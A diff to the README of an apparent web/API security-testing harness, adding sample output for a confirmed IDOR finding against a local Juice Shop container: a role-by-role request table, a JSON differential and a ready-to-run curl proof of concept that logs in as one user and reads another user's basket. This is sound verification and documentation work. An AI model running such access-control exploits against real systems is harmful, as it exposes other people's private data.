@@ -8,7 +8,11 @@ default outcome; a proof is the exception.
 
 Scope is deliberately narrow: authenticated Web/API discovery plus
 deterministic SAST-to-DAST verification. There is no binary exploitation, no
-fuzzing engine and no report-only mode that trusts a scanner.
+fuzzing engine and no report-only mode that trusts a scanner. Earlier
+prototype binary and crash-triage experiments (`radare2`/ASAN) were
+intentionally removed during the v0.1 architecture refactor, so the harness
+stays focused on deterministic, zero-false-positive web, API and SAST
+verification.
 
 ## Quickstart
 
@@ -46,6 +50,60 @@ Loopback and Docker-internal names are always allowed; a public host runs only
 when `scope.targets` names it (exactly, by wildcard or by CIDR) and no
 `scope.exclude` rule matches. Destructive methods (`DELETE`, `PURGE`) and the
 per-host request rate are enforced in Rust, not in a prompt.
+
+### Sample Output (Confirmed IDOR Proof)
+
+From the deterministic demo above (`mock` planner, Image `bkimminich/juice-shop:v17.1.1`),
+`/rest/basket/7` is not just flagged — it is replayed inside a fresh container
+with two throwaway accounts and the controls below:
+
+```text
+Severity: High — one account can read another account's data
+Endpoint: GET http://127.0.0.1:3000/rest/basket/7
+Proof:    data_leak
+
+role                          request                  status  result
+anonymous                     GET /rest/basket/7       401     login required
+user_a (attacker)             GET /rest/basket/7       200     $.data.UserId = 23 (user_b's basket)
+user_b (owner)                GET /rest/basket/7       200     identical document
+user_a (own-object control)   GET /rest/basket/6       200     $.data.UserId = 22 (user_a's basket)
+user_a (missing-object ctrl)  GET /rest/basket/100007  200     {"status":"success","data":null}
+```
+
+The differential is exactly the ownership field: the attacker's read matches
+the owner's view of basket 7 byte-for-byte, and differs from the attacker's own
+object only where the data belongs to someone else.
+
+```diff
+--- GET /rest/basket/7 as user_a
++++ GET /rest/basket/6 as user_a
+@@
+-  "UserId": 23,
++  "UserId": 22,
+@@
+-  "id": 7,
++  "id": 6,
+```
+
+Ready-to-run PoC (the token is a throwaway demo credential; every real report
+masks it as `<redacted>`):
+
+```bash
+# user_a logs in, then reads the basket id owned by user_b
+TOKEN=$(curl -sS -X POST http://127.0.0.1:3000/rest/user/login \
+  -H 'Content-Type: application/json' \
+  -d '{"email":"feral-user-a@example.test","password":"Harness-Passw0rd!"}' \
+  | jq -r .authentication.token)
+
+curl -i -sS -H "Authorization: Bearer $TOKEN" \
+  'http://127.0.0.1:3000/rest/basket/7'
+# HTTP/1.1 200 OK
+# {"status":"success","data":{"id":7,"UserId":23,...}}
+# Drop the header and the same request is refused with 401.
+```
+
+Full report and the raw differential capture:
+[`benchmarks/reports/juice-shop-demo.md`](benchmarks/reports/juice-shop-demo.md).
 
 ## engagement.toml: roles and request templates
 
